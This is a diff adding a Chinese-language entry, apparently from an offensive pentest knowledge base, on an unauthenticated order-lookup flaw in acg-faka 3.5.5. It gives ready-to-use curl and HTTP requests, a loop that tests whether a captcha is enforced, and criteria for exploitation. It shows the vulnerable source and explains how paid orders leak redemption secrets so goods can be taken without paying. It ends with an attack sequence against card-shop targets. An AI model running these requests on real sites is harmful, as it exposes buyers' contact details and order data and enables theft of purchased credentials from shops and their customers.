@@ -1,0 +1,102 @@
+# acg-faka 3.5.5 /user/api/index/query 匿名跨身份查单（含 secret 回吐）
+
+## 0. 系统识别
+- Cookie：`ACG-SHOP`（前端 JS `var cookieName = 'ACG-SHOP'`）
+- 路由：`/user/api/<Controller>/<action>`，action 驼峰（`commodity` / `query` / `secret` / `purchaseRecord/data`）
+- 查单页：`/user/index/query`（页面本身不带图形验证码控件）
+- 后台：`/admin`（异次元自家后台），主题常见 Haocang（獒藏）
+
+同组件更全面的模块判定基准见知识库 id=150
+（`acg-faka-异次元发卡-免登录用户-api-访问控制模型与判定基准-secret-query-commodity-card`）。
+**与 id=150 的差异（重要）**：id=150 记录的那台目标在 `query()` 前叠加了图形验证码（四种变体全回「验证码错误」，判该路不通）；
+本条目标（3.5.5）**根本没有 captcha 校验**，anonymous 请求直接返回数据。所以「acg-faka 的 query 打不了」是站点差异，不是产品定论——每台目标都要自己测 captcha 四种变体。
+
+## 1. 前置条件
+- 免登录：`app/Controller/User/Api/Index.php` 类注解为 `#[Interceptor([Waf::class, UserVisitor::class])]`，`UserVisitor` 只做访客识别，不是登录墙。
+- 已知目标订单的 **18 位纯数字订单号**（`trade_no`），或买家下单时填写的 **contact（邮箱/手机号）**。
+- 目标订单未设置「查单密码」（`password` 为空）。
+- 目标版本未额外叠加图形验证码。
+
+## 2. 请求
+
+### 2.1 按订单号查（最小 PoC）
+```http
+POST /user/api/index/query HTTP/1.1
+Host: TARGET
+Content-Type: application/x-www-form-urlencoded
+X-Requested-With: XMLHttpRequest
+
+keywords=866261110014212188&page=1&limit=10
+```
+```bash
+curl -s -X POST https://TARGET/user/api/index/query \
+  -H 'Content-Type: application/x-www-form-urlencoded' \
+  -H 'X-Requested-With: XMLHttpRequest' \
+  --data 'keywords=866261110014212188&page=1&limit=10'
+```
+
+响应（命中）：
+```json
+{"code":200,"data":{"list":[{"id":699,"trade_no":"866261110014212188","user_id":0,
+ "amount":43.09,"commodity_id":53,"create_time":"2026-11-10 01:42:12","status":0,
+ "contact":"zeus.test159@example.com"}],"total":1}}
+```
+无 Cookie、无任何登录态，读到的是**别人（另一 guest 身份）**的订单 → 水平越权成立。
+
+### 2.2 按买家邮箱反查其全部订单
+```bash
+curl -s -X POST https://TARGET/user/api/index/query \
+  -d 'keywords=zeus.test159%40example.com&page=1&limit=10'
+# → 同一个 total:1，命中 order id=699
+```
+`keywords` 不是 18 位数字时走 `whereIn("contact", 候选)` 分支，邮箱/手机号都能命中。
+
+### 2.3 验证码校验存在性测试（必须做）
+```bash
+for c in "keywords=X&page=1&limit=1" \
+         "keywords=X&page=1&limit=1&captcha=0000" \
+         "keywords=X&page=1&limit=1&captcha=0" \
+         "keywords=X&page=1&limit=1&captcha="; do
+  echo "== $c"; curl -s -X POST https://TARGET/user/api/index/query --data "$c"; echo
+done
+```
+- 四种响应**逐字段一致**、无「验证码错误」→ 本站不校验 captcha，可定性为可利用。
+- 任一出现「验证码错误」→ 本站叠加了 captcha，本接口在当前目标不通，转去 `secret`（参数名 `tradeNo`）或其它面。
+
+## 3. 判据
+| 观察 | 结论 |
+|---|---|
+| 200 且 `data.list` 含 `contact`/`trade_no`/`amount`/`status`，且与当前身份无关 | 未授权读取成立 |
+| `data.list[i].status == 1` 且无 `password` 字段，存在 `secret` | 该订单的兑换凭证已直接拿到（可直接使用） |
+| `status == 0` | secret 被剥（源码 `if ($item['status'] != 1) unset(...)`），只能拿到订单元数据 |
+| 返回 `password: true` 且无 `secret` | 订单设了查单密码，需爆破/绕过，放弃 |
+| 匿名访问 `/user/api/purchaseRecord/data?equal-id=<同id>` → `total: 0` | 对照组，反证 `query` 缺 owner 过滤（不是全局设计如此） |
+
+## 4. 源码依据（3.5.5 `app/Controller/User/Api/Index.php::query()`）
+```php
+$get->setColumn('id','trade_no','sku','secret','user_id','password','amount',...,'contact','race');
+// ... 无任何 where('user_id', ...) / session 归属条件 ...
+if (preg_match('/^\d{18}$/', $keywords)) {
+    $builder = $builder->where("trade_no", $keywords);
+} else {
+    $builder = $builder->whereIn("contact", $keywordsCandidates);
+}
+// 出口处理
+if ($item['status'] != 1)               { unset($item['secret']); }
+if (!empty($item['password']))          { $item['password'] = true; unset($item['secret']); }
+```
+- 限流：`Throttle::tooMany("query:ip:{$ip}", 30, 600)` → 每 IP 30 次/600s（≈每天 4320 次）。
+- 与 `purchaseRecord/data` 对比：后者强制 `where("owner", 当前uid)`，`equal-id` 过滤被 owner 条件夹死 → 越权只存在于 `query`。
+
+## 5. 失败/踩坑清单
+1. **参数名**：是 `keywords`，不是 `order_sn` / `trade_no` / `orderId`。传错不报参数缺失，统一回「未查询到相关信息」，别据此下「接口没问题」的结论。
+2. **验证码**：官方 main 无 captcha，但部分站点自行叠加。必须做 §2.3 四变体测试，不能凭版本号推断。
+3. **订单号不可枚举**：18 位纯数字 = 10^18，加上 30 次/600s 限流，纯爆破无意义。实际入口是订单号/邮箱的泄露面（订单确认页、支付页 URL、截图、客服工单、日志、同站其它接口回吐）。
+4. **secret 只在已支付且无查单密码时回吐**：拿到 status=0 的单只证明越权读，不能宣称「拿到凭证」。要出凭证需要目标存在已支付订单。
+5. **代理污染**：环境里有 HTTP_PROXY/HTTPS_PROXY 时 python urllib 会走代理，导致判据失真；用 `curl --noproxy '*'` 或 `http.client` 直连。
+6. **别把「自己下单查自己单」当漏洞**：必须读到 `user_id`/`contact` 与自己身份无关的订单，并给出 `purchaseRecord/data` 对照。
+
+## 6. 影响与定位
+- 影响面：跨身份读订单元数据（买家邮箱/手机号、金额、商品、支付方式、状态）；若目标存在已支付且未设查单密码的订单，等同**免支付取货**（等于绕过支付回调伪造这条经典路线）。
+- 严重度定级：medium（需先获得订单号或买家邮箱作为入口，非全量遍历；但一旦命中即直接泄露凭证）。
+- 对发卡站类目标的打法顺序：先 fingerprints 确认 acg-faka → 试 `query`（本条）→ 试 `secret`（tradeNo）→ 再考虑支付回调伪造。
